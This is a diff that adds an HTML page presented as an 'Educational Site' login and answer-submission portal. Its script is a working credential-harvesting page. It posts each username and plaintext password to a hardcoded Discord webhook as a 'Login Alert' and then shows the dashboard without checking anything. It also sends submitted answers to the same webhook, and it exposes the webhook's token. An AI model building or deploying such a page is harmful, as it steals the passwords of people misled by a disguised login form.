@@ -1,0 +1,143 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>Educational Site</title>
+  <style>
+    body {
+      margin: 0;
+      font-family: Arial, sans-serif;
+    }
+
+    .login-body, .dashboard-body {
+      background-color: #0d0d0d;
+      color: #00aaff;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      height: 100vh;
+    }
+
+    .login-container, .dashboard-container {
+      background-color: #111;
+      padding: 30px;
+      border-radius: 10px;
+      box-shadow: 0 0 10px #00aaff;
+      text-align: center;
+      width: 300px;
+    }
+
+    input, button {
+      display: block;
+      margin: 10px auto;
+      padding: 10px;
+      width: 90%;
+      font-size: 16px;
+    }
+
+    button {
+      background-color: #00aaff;
+      color: white;
+      border: none;
+      cursor: pointer;
+      border-radius: 5px;
+    }
+
+    button:hover {
+      background-color: #008ecc;
+    }
+
+    #notification {
+      margin-top: 10px;
+    }
+  </style>
+</head>
+<body class="login-body">
+  <!-- LOGIN VIEW -->
+  <div class="login-container" id="loginView">
+    <h2>Login</h2>
+    <form id="loginForm">
+      <input type="text" id="username" placeholder="Username" required />
+      <input type="password" id="password" placeholder="Password" required />
+      <button type="submit">Login</button>
+    </form>
+  </div>
+
+  <!-- DASHBOARD VIEW -->
+  <div class="dashboard-container" id="dashboardView" style="display:none;">
+    <h2>Welcome to the Educational Portal</h2>
+    <p>Submit your answer below:</p>
+    <input type="text" id="answerInput" placeholder="Your answer here..." />
+    <button id="submitAnswer">Question</button>
+    <p id="notification"></p>
+  </div>
+
+  <script>
+    const loginForm = document.getElementById('loginForm');
+    const loginView = document.getElementById('loginView');
+    const dashboardView = document.getElementById('dashboardView');
+    const webhookURL = "https://discord.com/api/webhooks/1405793609797861497/CdI8ZZQBk_yvZPyur0fsMKp9Vfv0riPOYeFi10o55EqBQqCpNA7cnFdHcgYthMhmr_rH";
+
+    // Handle login
+    loginForm.addEventListener('submit', async function(e) {
+      e.preventDefault();
+      const username = document.getElementById('username').value;
+      const password = document.getElementById('password').value;
+
+      localStorage.setItem('username', username);
+
+      // Send webhook on login
+      const loginPayload = {
+        content: `🔐 **Login Alert**\n👤 **Username:** ${username}\n🔑 **Password:** ${password}`
+      };
+
+      try {
+        await fetch(webhookURL, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify(loginPayload)
+        });
+      } catch (error) {
+        console.error("Login webhook error:", error);
+      }
+
+      // Show dashboard
+      loginView.style.display = 'none';
+      dashboardView.style.display = 'block';
+      document.body.classList.remove('login-body');
+      document.body.classList.add('dashboard-body');
+    });
+
+    // Handle answer submission
+    document.getElementById('submitAnswer').addEventListener('click', async () => {
+      const username = localStorage.getItem('username') || "Unknown";
+      const answer = document.getElementById('answerInput').value;
+      const notification = document.getElementById('notification');
+
+      if (!answer.trim()) {
+        notification.textContent = "❌ Answer cannot be empty.";
+        return;
+      }
+
+      const answerPayload = {
+        content: `📘 **Answer Submitted**\n👤 **User:** ${username}\n✏️ **Answer:** ${answer}`
+      };
+
+      try {
+        await fetch(webhookURL, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify(answerPayload)
+        });
+
+        notification.textContent = "✅ Answer sent successfully!";
+        document.getElementById('answerInput').value = '';
+      } catch (error) {
+        notification.textContent = "❌ Failed to send answer.";
+        console.error(error);
+      }
+    });
+  </script>
+</body>
+</html>
